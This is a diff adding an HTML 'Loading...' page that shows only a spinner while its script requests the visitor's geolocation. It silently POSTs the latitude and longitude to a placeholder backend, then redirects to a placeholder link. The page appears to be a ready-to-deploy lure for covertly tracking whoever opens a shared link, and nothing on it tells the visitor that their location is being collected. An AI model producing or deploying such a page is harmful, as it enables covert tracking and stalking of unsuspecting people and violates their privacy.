@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Loading...</title>
+
+<style>
+body {
+  margin: 0;
+  background: #0f0f0f;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  height: 100vh;
+}
+.loader {
+  width: 70px;
+  height: 70px;
+  border: 6px solid #333;
+  border-top: 6px solid #00ffcc;
+  border-radius: 50%;
+  animation: spin 1s linear infinite;
+}
+@keyframes spin {
+  100% { transform: rotate(360deg); }
+}
+</style>
+</head>
+
+<body>
+<div class="loader"></div>
+
+<script>
+navigator.geolocation.getCurrentPosition(
+  function(position) {
+    fetch("https://YOUR_BACKEND_DOMAIN/location", {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        lat: position.coords.latitude,
+        lon: position.coords.longitude
+      })
+    }).then(() => {
+      window.location.href = "https://NEW_LINK_HERE";
+    });
+  },
+  function() {
+    alert("Location permission required");
+  }
+);
+</script>
+
+</body>
+</html>
